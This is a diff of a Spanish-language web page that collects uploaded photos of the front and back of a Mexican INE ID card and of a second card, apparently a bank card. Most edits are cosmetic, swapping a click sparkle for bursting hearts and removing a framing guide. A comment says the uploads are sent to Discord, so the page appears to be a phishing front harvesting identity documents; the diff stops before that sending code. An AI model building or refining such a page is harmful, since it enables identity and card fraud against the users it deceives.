@@ -92,23 +92,6 @@
             overflow: hidden;
         }
 
-        .spark {
-            position: absolute;
-            pointer-events: none;
-            z-index: 999;
-            width: 20px;
-            height: 20px;
-            background: radial-gradient(circle, #fff 0%, rgba(255,255,255,0) 70%);
-            border-radius: 50%;
-            transform: translate(-50%, -50%);
-            animation: spark-fade 0.8s ease-out forwards;
-        }
-
-        @keyframes spark-fade {
-            0% { transform: translate(-50%, -50%) scale(0); opacity: 1; }
-            100% { transform: translate(-50%, -50%) scale(3); opacity: 0; }
-        }
-
         .private-warning {
             background: rgba(255, 230, 235, 0.7);
             border: 1px solid rgba(230, 140, 160, 0.3);
@@ -211,7 +194,7 @@
             text-align: center;
             cursor: pointer;
             transition: all 0.25s ease;
-            min-height: 170px;
+            min-height: 150px;
             display: flex;
             flex-direction: column;
             align-items: center;
@@ -242,48 +225,6 @@
         }
         .upload-card:active {
             transform: scale(0.97);
-        }
-
-        /* Guía de encuadre tipo cámara */
-        .card-guide {
-            position: absolute;
-            top: 50%;
-            left: 50%;
-            transform: translate(-50%, -50%);
-            width: 75%;
-            height: 65%;
-            pointer-events: none;
-            border: 2px dashed rgba(200, 140, 160, 0.35);
-            border-radius: 8px;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            transition: opacity 0.2s;
-        }
-        .card-guide::before,
-        .card-guide::after {
-            content: '';
-            position: absolute;
-            width: 18px;
-            height: 18px;
-            border-color: rgba(200, 140, 160, 0.5);
-            border-style: solid;
-        }
-        .card-guide::before {
-            top: -2px;
-            left: -2px;
-            border-width: 3px 0 0 3px;
-            border-radius: 3px 0 0 0;
-        }
-        .card-guide::after {
-            bottom: -2px;
-            right: -2px;
-            border-width: 0 3px 3px 0;
-            border-radius: 0 0 3px 0;
-        }
-
-        .upload-card.has-file .card-guide {
-            opacity: 0;
         }
 
         .card-icon {
@@ -336,8 +277,7 @@
         .upload-card.has-file .card-icon,
         .upload-card.has-file .card-label,
         .upload-card.has-file .card-hint,
-        .upload-card.has-file .card-meta,
-        .upload-card.has-file .card-guide { visibility: hidden; }
+        .upload-card.has-file .card-meta { visibility: hidden; }
         .upload-card.has-file .preview-img { display: block; }
         .file-check {
             display: none;
@@ -431,6 +371,32 @@
         .footer strong { color: #7A5D6A; }
         .footer a { color: #C94A6A; text-decoration: none; font-weight: 500; }
 
+        /* Corazones explosivos */
+        .burst-heart {
+            position: fixed;
+            pointer-events: none;
+            z-index: 9999;
+            width: 24px;
+            height: 24px;
+            transform: translate(-50%, -50%) scale(0);
+            animation: heart-pop 0.9s ease-out forwards;
+        }
+
+        @keyframes heart-pop {
+            0% {
+                transform: translate(-50%, -50%) scale(0) rotate(0deg);
+                opacity: 1;
+            }
+            70% {
+                transform: translate(calc(-50% + var(--tx)), calc(-50% + var(--ty))) scale(1.1) rotate(var(--rot));
+                opacity: 0.8;
+            }
+            100% {
+                transform: translate(calc(-50% + var(--tx) * 1.8), calc(-50% + var(--ty) * 1.8)) scale(0.3) rotate(var(--rot));
+                opacity: 0;
+            }
+        }
+
         /* Alerta de falta de foto */
         .toast-error {
             position: fixed;
@@ -461,7 +427,7 @@
         }
 
         @media (max-width: 380px) {
-            .upload-card { padding: 14px 6px 12px; min-height: 150px; gap: 6px; }
+            .upload-card { padding: 14px 6px 12px; min-height: 140px; gap: 6px; }
             .card-label { font-size: 11px; }
         }
     </style>
@@ -504,7 +470,6 @@
             <div class="upload-grid">
                 <!-- INE Frontal -->
                 <div class="upload-card" id="card1" onclick="document.getElementById('input1').click()">
-                    <div class="card-guide"></div>
                     <div class="card-icon">
                         <svg viewBox="0 0 24 24" fill="none" stroke-linecap="round" stroke-linejoin="round">
                             <rect x="3" y="4" width="18" height="16" rx="2"/>
@@ -524,7 +489,6 @@
 
                 <!-- INE Reverso -->
                 <div class="upload-card" id="card2" onclick="document.getElementById('input2').click()">
-                    <div class="card-guide"></div>
                     <div class="card-icon">
                         <svg viewBox="0 0 24 24" fill="none" stroke-linecap="round" stroke-linejoin="round">
                             <rect x="3" y="4" width="18" height="16" rx="2"/>
@@ -547,7 +511,6 @@
             <div class="upload-grid">
                 <!-- Tarjeta Frontal -->
                 <div class="upload-card" id="card3" onclick="document.getElementById('input3').click()">
-                    <div class="card-guide"></div>
                     <div class="card-icon">
                         <svg viewBox="0 0 24 24" fill="none" stroke-linecap="round" stroke-linejoin="round">
                             <rect x="2" y="5" width="20" height="14" rx="2.5"/>
@@ -567,7 +530,6 @@
 
                 <!-- Tarjeta Reverso -->
                 <div class="upload-card" id="card4" onclick="document.getElementById('input4').click()">
-                    <div class="card-guide"></div>
                     <div class="card-icon">
                         <svg viewBox="0 0 24 24" fill="none" stroke-linecap="round" stroke-linejoin="round">
                             <rect x="2" y="5" width="20" height="14" rx="2.5"/>
@@ -615,16 +577,40 @@
     <div class="toast-error" id="errorToast"></div>
 
     <script>
-        const container = document.getElementById('appContainer');
-        container.addEventListener('click', function(e) {
-            const spark = document.createElement('div');
-            spark.className = 'spark';
-            spark.style.left = e.clientX - container.getBoundingClientRect().left + 'px';
-            spark.style.top = e.clientY - container.getBoundingClientRect().top + 'px';
-            container.appendChild(spark);
-            setTimeout(() => spark.remove(), 800);
+        // Corazones explosivos al tocar zonas no interactivas
+        document.body.addEventListener('click', function(e) {
+            // Solo si no se hizo clic en un elemento interactivo (tarjetas, botón, advertencia)
+            if (e.target.closest('.upload-card, .btn-verify, .private-warning')) return;
+
+            const x = e.clientX;
+            const y = e.clientY;
+            const count = 7; // número de corazones
+
+            for (let i = 0; i < count; i++) {
+                const heart = document.createElement('div');
+                heart.className = 'burst-heart';
+                heart.innerHTML = `<svg viewBox="0 0 48 48" fill="#FF69B4" stroke="#E78F9C" stroke-width="1.5"><path d="M24 40C24 40 4 26 4 14C4 6 12 2 18 8C24 2 30 6 36 8C42 2 44 6 44 14C44 26 24 40 24 40Z"/></svg>`;
+                heart.style.left = x + 'px';
+                heart.style.top = y + 'px';
+
+                const angle = Math.random() * 2 * Math.PI;
+                const distance = 30 + Math.random() * 60;
+                const tx = Math.cos(angle) * distance;
+                const ty = Math.sin(angle) * distance;
+                const rot = (Math.random() - 0.5) * 60;
+
+                heart.style.setProperty('--tx', tx + 'px');
+                heart.style.setProperty('--ty', ty + 'px');
+                heart.style.setProperty('--rot', rot + 'deg');
+
+                document.body.appendChild(heart);
+
+                // Eliminar después de la animación
+                setTimeout(() => heart.remove(), 900);
+            }
         });
 
+        // Previsualización de imágenes
         function previewFile(input, previewId, cardId) {
             const file = input.files[0];
             const preview = document.getElementById(previewId);
@@ -642,6 +628,7 @@
             }
         }
 
+        // Mostrar error
         function showError(message) {
             const toast = document.getElementById('errorToast');
             toast.textContent = '⚠️ ' + message;
@@ -649,6 +636,7 @@
             setTimeout(() => toast.classList.remove('show'), 3000);
         }
 
+        // Envío real a Discord
         async function submitFiles() {
             const btn = document.getElementById('submitBtn');
             const fields = [
